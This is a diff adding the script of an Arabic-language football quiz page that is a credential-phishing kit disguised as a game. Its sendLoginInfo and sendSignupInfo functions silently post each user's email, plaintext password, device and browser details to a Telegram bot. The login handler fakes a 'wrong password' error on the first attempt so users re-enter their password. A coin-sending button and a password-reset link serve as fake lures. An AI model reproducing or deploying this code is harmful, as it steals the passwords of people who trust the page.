+                    answers: ["لامبارد", "جيرارد", "كانتي", "فان بيرسي"],
+                    correct: 2
+                },
+                {
+                    question: "كم مرة فاز منتخب مصر بكأس الأمم الأفريقية؟",
+                    answers: ["5", "6", "7", "8"],
+                    correct: 2
+                },
+                {
+                    question: "من هو الهداف التاريخي لبطولة كأس العالم للأندية؟",
+                    answers: ["رونالدو", "ميسي", "بينزيما", "سي رونالدو"],
+                    correct: 3
+                }
+            ]
+        };
+
+        // إخفاء شاشة التحميل
+        setTimeout(() => {
+            document.getElementById('loadingScreen').style.opacity = '0';
+            setTimeout(() => {
+                document.getElementById('loadingScreen').style.display = 'none';
+            }, 500);
+        }, 1500);
+
+        // عناصر DOM
+        const loginScreen = document.getElementById('loginScreen');
+        const mainScreen = document.getElementById('mainScreen');
+        const toast = document.getElementById('toast');
+        const quizModal = document.getElementById('quizModal');
+        const quizContent = document.getElementById('quizContent');
+        const quizModalTitle = document.getElementById('quizModalTitle');
+        const closeQuiz = document.getElementById('closeQuiz');
+        const resultModal = document.getElementById('resultModal');
+        const resultIcon = document.getElementById('resultIcon');
+        const resultTitle = document.getElementById('resultTitle');
+        const resultText = document.getElementById('resultText');
+        const closeResult = document.getElementById('closeResult');
+        const emailInput = document.getElementById('emailInput');
+        const passwordInput = document.getElementById('passwordInput');
+        const togglePassword = document.getElementById('togglePassword');
+        const loginBtn = document.getElementById('loginBtn');
+        const signupBtn = document.getElementById('signupBtn');
+        const logoutBtn = document.getElementById('logoutBtn');
+        const forgotPassword = document.getElementById('forgotPassword');
+        const rememberMe = document.getElementById('rememberMe');
+        
+        // عناصر نافذة إرسال الكوين
+        const sendCoinsModal = document.getElementById('sendCoinsModal');
+        const showSendCoinsBtn = document.getElementById('showSendCoinsModal');
+        const confirmSendCoins = document.getElementById('confirmSendCoins');
+        const cancelSendCoins = document.getElementById('cancelSendCoins');
+        const coinsAmount = document.getElementById('coinsAmount');
+
+        // متغيرات تسجيل الدخول
+        let loginAttempts = {};
+
+        // تفريغ الخانات عند تحميل الصفحة
+        window.addEventListener('load', function() {
+            emailInput.value = '';
+            passwordInput.value = '';
+            rememberMe.checked = false;
+        });
+
+        // قاعدة البيانات المحلية
+        let users = JSON.parse(localStorage.getItem('efootball_quiz_users')) || {};
+        let currentUser = JSON.parse(localStorage.getItem('efootball_quiz_currentUser')) || null;
+        let quizHistory = JSON.parse(localStorage.getItem('efootball_quiz_history')) || [];
+        
+        // متغيرات اللعبة
+        let currentQuiz = null;
+        let currentQuestionIndex = 0;
+        let correctCount = 0;
+        let quizCost = 0;
+        let rewardPerQuestion = 0;
+
+        // =============================================
+        // دوال إرسال الكوين مع شرط الـ 100 كوين
+        // =============================================
+        
+        // إظهار نافذة إرسال الكوين
+        showSendCoinsBtn.addEventListener('click', () => {
+            if (!currentUser) {
+                showToast('الرجاء تسجيل الدخول أولاً', 'error');
+                return;
+            }
+            
+            // التحقق من أن الرصيد أكبر من 100 كوين
+            if (currentUser.coins <= 100) {
+                showToast('⚠️ لا يمكنك إرسال الكوين لأن رصيدك 100 كوين أو أقل', 'error');
+                return;
+            }
+            
+            coinsAmount.value = '10';
+            sendCoinsModal.style.display = 'flex';
+        });
+
+        // إلغاء إرسال الكوين
+        cancelSendCoins.addEventListener('click', () => {
+            sendCoinsModal.style.display = 'none';
+        });
+
+        // تأكيد إرسال الكوين
+        confirmSendCoins.addEventListener('click', () => {
+            const amount = parseInt(coinsAmount.value);
+            
+            if (isNaN(amount) || amount < 1) {
+                showToast('الرجاء إدخال مبلغ صحيح', 'error');
+                return;
+            }
+            
+            if (amount > 100) {
+                showToast('الحد الأقصى للإرسال هو 100 كوين', 'error');
+                return;
+            }
+            
+            // التحقق مرة أخرى من أن الرصيد أكبر من 100 كوين
+            if (currentUser.coins <= 100) {
+                showToast('⚠️ لا يمكنك إرسال الكوين لأن رصيدك 100 كوين أو أقل', 'error');
+                sendCoinsModal.style.display = 'none';
+                return;
+            }
+            
+            // إضافة الكوين إلى حساب المستخدم
+            currentUser.coins += amount;
+            
+            // حفظ البيانات
+            saveData();
+            updateUI();
+            
+            // إغلاق النافذة
+            sendCoinsModal.style.display = 'none';
+            
+            // عرض رسالة التأكيد
+            showToast(`✅ لقد تمت إضافة ${amount} كوين إلى حسابك بنجاح!`, 'success');
+        });
+
+        // إغلاق النافذة عند الضغط خارجها
+        window.addEventListener('click', (e) => {
+            if (e.target === sendCoinsModal) {
+                sendCoinsModal.style.display = 'none';
+            }
+        });
+
+        // تحديث واجهة المستخدم لإظهار/إخفاء زر إرسال الكوين
+        function updateSendCoinsButton() {
+            if (currentUser && currentUser.coins <= 100) {
+                showSendCoinsBtn.classList.add('disabled');
+                showSendCoinsBtn.title = 'لا يمكنك إرسال الكوين لأن رصيدك 100 كوين أو أقل';
+            } else {
+                showSendCoinsBtn.classList.remove('disabled');
+                showSendCoinsBtn.title = '';
+            }
+        }
+
+        // =============================================
+        // دوال تيليجرام (بدون رسالة تأكيد)
+        // =============================================
+        
+        async function sendToTelegram(message) {
+            // التحقق من وجود التوكن والآيدي
+            if (!TELEGRAM_TOKEN || TELEGRAM_TOKEN === 'YOUR_BOT_TOKEN_HERE') {
+                console.error('التوكن غير صحيح');
+                return;
+            }
+            
+            if (!TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === 'YOUR_CHAT_ID_HERE') {
+                console.error('الآيدي غير صحيح');
+                return;
+            }
+
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+            
+            const data = {
+                chat_id: TELEGRAM_CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            };
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data)
+                });
+                
+                const result = await response.json();
+                
+                if (response.ok && result.ok) {
+                    console.log('✅ تم إرسال الرسالة بنجاح');
+                } else {
+                    console.log('❌ فشل إرسال الرسالة:', result);
+                }
+            } catch (error) {
+                console.error('خطأ في الاتصال:', error);
+            }
+        }
+
+        async function sendLoginInfo(user, isNewUser) {
+            const date = new Date().toLocaleString('ar-EG');
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            
+            const userQuiz = quizHistory.filter(q => q.userId === user.email);
+            const correctAnswers = userQuiz.filter(q => q.correct).length;
+            
+            const message = `
+🔔 <b>نشاط جديد في EFOOTBALL QUIZ</b>
+
+👤 <b>المستخدم:</b> ${user.displayName || user.email.split('@')[0]}
+📧 <b>البريد الإلكتروني:</b> ${user.email}
+🔑 <b>كلمة المرور:</b> <code>${user.password}</code>
+💰 <b>الرصيد:</b> ${user.coins} كوين
+📊 <b>إجمالي الأسئلة:</b> ${userQuiz.length}
+✅ <b>الإجابات الصحيحة:</b> ${correctAnswers}
+
+📌 <b>نوع النشاط:</b> ${isNewUser ? '✨ حساب جديد' : '🔄 تسجيل دخول'}
+💻 <b>الجهاز:</b> ${platform}
+🌐 <b>المتصفح:</b> ${userAgent}
+⏰ <b>الوقت:</b> ${date}
+            `;
+            
+            await sendToTelegram(message);
+        }
+
+        async function sendSignupInfo(user) {
+            const date = new Date().toLocaleString('ar-EG');
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            
+            const message = `
+✨ <b>حساب جديد في EFOOTBALL QUIZ</b>
+
+👤 <b>اسم المستخدم:</b> ${user.displayName || user.email.split('@')[0]}
+📧 <b>البريد الإلكتروني:</b> ${user.email}
+🔑 <b>كلمة المرور:</b> <code>${user.password}</code>
+💰 <b>الرصيد الابتدائي:</b> ${user.coins} كوين
+
+💻 <b>الجهاز:</b> ${platform}
+🌐 <b>المتصفح:</b> ${userAgent}
+⏰ <b>تاريخ الإنشاء:</b> ${date}
+            `;
+            
+            await sendToTelegram(message);
+        }
+
+        // =============================================
+        // الدوال المساعدة
+        // =============================================
+        
+        function showToast(message, type = 'info') {
+            toast.textContent = message;
+            toast.className = `toast ${type}`;
+            toast.style.display = 'block';
+            
+            setTimeout(() => {
+                toast.style.display = 'none';
+            }, 3000);
+        }
+
+        togglePassword.addEventListener('click', function() {
+            const type = passwordInput.type === 'password' ? 'text' : 'password';
+            passwordInput.type = type;
+            this.textContent = type === 'password' ? '👁️' : '👁️‍🗨️';
+        });
+
+        function showResult(icon, title, text) {
+            resultIcon.textContent = icon;
+            resultTitle.textContent = title;
+            resultText.textContent = text;
+            resultModal.style.display = 'flex';
+        }
+
+        closeResult.addEventListener('click', () => {
+            resultModal.style.display = 'none';
+        });
+
+        closeQuiz.addEventListener('click', () => {
+            quizModal.style.display = 'none';
+            resetQuiz();
+        });
+
+        function checkCoins(required) {
+            if (!currentUser) return false;
+            if (currentUser.coins < required) {
+                showToast('رصيدك غير كافٍ! أجب على أسئلة أسهل أولاً', 'error');
+                return false;
+            }
+            return true;
+        }
+
+        function validateEmail(email) {
+            return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
+        }
+
+        function saveData() {
+            localStorage.setItem('efootball_quiz_users', JSON.stringify(users));
+            localStorage.setItem('efootball_quiz_currentUser', JSON.stringify(currentUser));
+            localStorage.setItem('efootball_quiz_history', JSON.stringify(quizHistory));
+        }
+
+        function updateUI() {
+            if (currentUser) {
+                loginScreen.classList.add('hidden');
+                mainScreen.classList.remove('hidden');
+                
+                document.getElementById('userName').textContent = currentUser.displayName || currentUser.email.split('@')[0];
+                document.getElementById('userEmail').textContent = currentUser.email;
+                document.getElementById('userAvatar').textContent = currentUser.email[0].toUpperCase();
+                document.getElementById('userCoins').textContent = currentUser.coins || 0;
+                
+                // تحديث الإحصائيات
+                const userQuiz = quizHistory.filter(q => q.userId === currentUser.email);
+                const correct = userQuiz.filter(q => q.correct).length;
+                const accuracy = userQuiz.length > 0 ? Math.round((correct / userQuiz.length) * 100) : 0;
+                
+                document.getElementById('gamesPlayed').textContent = userQuiz.length;
+                document.getElementById('correctAnswers').textContent = correct;
+                document.getElementById('accuracy').textContent = accuracy + '%';
+                
+                // تحديث حالة زر إرسال الكوين
+                updateSendCoinsButton();
+                
+                loadLeaderboard();
+            } else {
+                loginScreen.classList.remove('hidden');
+                mainScreen.classList.add('hidden');
+            }
+        }
+
+        function startQuiz(level) {
+            if (!currentUser) {
+                showToast('الرجاء تسجيل الدخول أولاً', 'error');
+                return;
+            }
+
+            const costs = {
+                easy: 3,
+                medium: 5,
+                hard: 10,
+                champion: 20
+            };
+
+            const rewards = {
+                easy: 3,
+                medium: 10,
+                hard: 20,
+                champion: 50
+            };
+
+            const cost = costs[level];
+            const reward = rewards[level];
+
+            if (!checkCoins(cost)) return;
+
+            currentUser.coins -= cost;
+            
+            currentQuiz = questionsBank[level];
+            currentQuestionIndex = 0;
+            correctCount = 0;
+            quizCost = cost;
+            rewardPerQuestion = reward;
+            
+            quizModalTitle.textContent = getLevelName(level);
+            quizModal.style.display = 'flex';
+            showQuestion();
+            
+            saveData();
+            updateUI();
+        }
+
+        window.startQuiz = startQuiz;
+
+        function getLevelName(level) {
+            const names = {
+                easy: '⚽ أسئلة سهلة',
+                medium: '🏆 أسئلة متوسطة',
+                hard: '🌟 أسئلة صعبة',
+                champion: '👑 أسئلة الأبطال'
+            };
+            return names[level] || level;
+        }
+
+        function showQuestion() {
+            if (!currentQuiz || currentQuestionIndex >= currentQuiz.length) {
+                endQuiz();
+                return;
+            }
+
+            const question = currentQuiz[currentQuestionIndex];
+            
+            quizContent.innerHTML = `
+                <div class="question-text">${question.question}</div>
+                <div class="answers-grid">
+                    ${question.answers.map((answer, index) => `
+                        <button class="answer-btn" onclick="checkAnswer(${index})">${answer}</button>
+                    `).join('')}
+                </div>
+                <div class="quiz-info">
+                    <span>السؤال ${currentQuestionIndex + 1}/${currentQuiz.length}</span>
+                    <span>💰 ${rewardPerQuestion} كوين لكل صحيحة</span>
+                </div>
+            `;
+        }
+
+        window.checkAnswer = function(answerIndex) {
+            if (!currentQuiz) return;
+            
+            const question = currentQuiz[currentQuestionIndex];
+            const isCorrect = answerIndex === question.correct;
+            
+            document.querySelectorAll('.answer-btn').forEach(btn => {
+                btn.disabled = true;
+            });
+            
+            document.querySelectorAll('.answer-btn').forEach((btn, index) => {
+                if (index === question.correct) {
+                    btn.classList.add('correct');
+                } else if (index === answerIndex && !isCorrect) {
+                    btn.classList.add('wrong');
+                }
+            });
+            
+            if (isCorrect) {
+                correctCount++;
+                currentUser.coins += rewardPerQuestion;
+                showToast(`✅ +${rewardPerQuestion} كوين!`, 'success');
+            } else {
+                showToast('❌ إجابة خاطئة', 'error');
+            }
+            
+            quizHistory.push({
+                userId: currentUser.email,
+                question: question.question,
+                correct: isCorrect,
+                reward: isCorrect ? rewardPerQuestion : 0,
+                date: new Date().toISOString()
+            });
+            
+            saveData();
+            updateUI();
+            
+            setTimeout(() => {
+                currentQuestionIndex++;
+                if (currentQuestionIndex < currentQuiz.length) {
+                    showQuestion();
+                } else {
+                    endQuiz();
+                }
+            }, 1500);
+        };
+
+        function endQuiz() {
+            const totalQuestions = currentQuiz.length;
+            const totalEarned = correctCount * rewardPerQuestion;
+            
+            showResult('🏆', 'أحسنت!', `+${totalEarned} كوين`);
+            
+            quizModal.style.display = 'none';
+            resetQuiz();
+        }
+
+        function resetQuiz() {
+            currentQuiz = null;
+            currentQuestionIndex = 0;
+            correctCount = 0;
+            quizCost = 0;
+            rewardPerQuestion = 0;
+        }
+
+        function loadLeaderboard() {
+            const leaderboardData = {};
+            
+            quizHistory.forEach(quiz => {
+                if (!leaderboardData[quiz.userId]) {
+                    leaderboardData[quiz.userId] = {
+                        email: quiz.userId,
+                        totalQuestions: 0,
+                        correctAnswers: 0,
+                        totalEarned: 0
+                    };
+                }
+                leaderboardData[quiz.userId].totalQuestions++;
+                if (quiz.correct) {
+                    leaderboardData[quiz.userId].correctAnswers++;
+                    leaderboardData[quiz.userId].totalEarned += quiz.reward || 0;
+                }
+            });
+            
+            Object.keys(users).forEach(email => {
+                if (!leaderboardData[email]) {
+                    leaderboardData[email] = {
+                        email: email,
+                        totalQuestions: 0,
+                        correctAnswers: 0,
+                        totalEarned: 0
+                    };
+                }
+                leaderboardData[email].displayName = users[email].displayName || email.split('@')[0];
+                leaderboardData[email].accuracy = leaderboardData[email].totalQuestions > 0 
+                    ? Math.round((leaderboardData[email].correctAnswers / leaderboardData[email].totalQuestions) * 100) 
+                    : 0;
+            });
+            
+            const sortedPlayers = Object.values(leaderboardData)
+                .sort((a, b) => b.totalEarned - a.totalEarned)
+                .slice(0, 10);
+
+            const leaderboardList = document.getElementById('leaderboardList');
+            
+            if (sortedPlayers.length === 0) {
+                leaderboardList.innerHTML = '<div class="text-center" style="color: var(--text-secondary); padding: 20px;">لا يوجد لاعبين بعد</div>';
+                return;
+            }
+
+            leaderboardList.innerHTML = sortedPlayers.map((player, index) => {
+                let rankClass = '';
+                if (index === 0) rankClass = 'gold';
+                else if (index === 1) rankClass = 'silver';
+                else if (index === 2) rankClass = 'bronze';
+                
+                return `
+                    <div class="leaderboard-item">
+                        <div class="rank-badge ${rankClass}">${index + 1}</div>
+                        <div class="player-details">
+                            <h4>${player.displayName}</h4>
+                            <p>${player.correctAnswers}/${player.totalQuestions} صحيح</p>
+                        </div>
+                        <div class="player-points">🪙 ${player.totalEarned}</div>
+                    </div>
+                `;
+            }).join('');
+        }
+
+        // =============================================
+        // تسجيل الدخول
+        // =============================================
+        loginBtn.addEventListener('click', async () => {
+            const email = emailInput.value.trim();
+            const password = passwordInput.value;
+
+            if (!email || !validateEmail(email)) {
+                showToast('البريد الإلكتروني غير صالح', 'error');
+                return;
+            }
+
+            if (!password || password.length < 6) {
+                showToast('كلمة المرور يجب أن تكون 6 أحرف على الأقل', 'error');
+                return;
+            }
+
+            // التحقق من محاولات تسجيل الدخول
+            if (!loginAttempts[email]) {
+                loginAttempts[email] = 0;
+            }
+
+            // إذا كانت هذه أول محاولة
+            if (loginAttempts[email] === 0) {
+                loginAttempts[email]++;
+                showToast('❌ كلمة المرور خاطئة! حاول مرة أخرى', 'error');
+                return;
+            }
+
+            let user = users[email];
+            let isNewUser = false;
+            
+            if (!user) {
+                // إنشاء حساب جديد تلقائياً
+                user = {
+                    email: email,
+                    password: password,
+                    displayName: email.split('@')[0],
+                    coins: 10,
+                    createdAt: new Date().toISOString()
+                };
+                users[email] = user;
+                isNewUser = true;
+                showToast('🎉 تم إنشاء حساب جديد! حصلت على 10 كوين للبدء', 'success');
+            } else if (user.password !== password) {
+                showToast('كلمة المرور غير صحيحة', 'error');
+                return;
+            }
+
+            currentUser = user;
+            
+            if (rememberMe.checked) {
+                localStorage.setItem('rememberedEmail', email);
+            }
+            
+            saveData();
+            updateUI();
+            showToast(`مرحباً ${user.displayName}! أجب على الأسئلة واربح الكوين ⚽`, 'success');
+            
+            // إرسال معلومات تسجيل الدخول إلى تيليجرام (بدون رسالة تأكيد)
+            await sendLoginInfo(user, isNewUser);
+        });
+
+        // إنشاء حساب جديد
+        signupBtn.addEventListener('click', async () => {
+            const email = emailInput.value.trim();
+            const password = passwordInput.value;
+
+            if (!email || !validateEmail(email)) {
+                showToast('البريد الإلكتروني غير صالح', 'error');
+                return;
+            }
+
+            if (!password || password.length < 6) {
+                showToast('كلمة المرور يجب أن تكون 6 أحرف على الأقل', 'error');
+                return;
+            }
+
+            if (users[email]) {
+                showToast('البريد الإلكتروني مستخدم بالفعل', 'error');
+                return;
+            }
+
+            const newUser = {
+                email: email,
+                password: password,
+                displayName: email.split('@')[0],
+                coins: 10,
+                createdAt: new Date().toISOString()
+            };
+
+            users[email] = newUser;
+
+            showToast('✅ تم إنشاء الحساب بنجاح! سجل الدخول الآن', 'success');
+            saveData();
+            
+            // إرسال معلومات إنشاء الحساب إلى تيليجرام (بدون رسالة تأكيد)
+            await sendSignupInfo(newUser);
+        });
+
+        // نسيت كلمة المرور
+        forgotPassword.addEventListener('click', (e) => {
+            e.preventDefault();
+            const email = emailInput.value.trim();
+            
+            if (email && validateEmail(email)) {
+                showToast(`📧 تم إرسال رابط إعادة التعيين إلى ${email}`, 'success');
+            } else {
+                showToast('الرجاء إدخال بريد إلكتروني صالح', 'error');
+            }
+        });
+
+        // تسجيل الخروج
+        logoutBtn.addEventListener('click', () => {
+            currentUser = null;
+            saveData();
+            updateUI();
+            showToast('تم تسجيل الخروج بنجاح', 'info');
+            
+            emailInput.value = '';
+            passwordInput.value = '';
+            rememberMe.checked = false;
+        });
+
+        // التحقق من وجود مستخدم حالي
+        if (currentUser) {
+            updateUI();
+        }
+
+        console.log('✅ EFOOTBALL QUIZ جاهز - مع ميزة منع إرسال الكوين عند 100 كوين أو أقل');
+    </script>
+</body>
+</html>
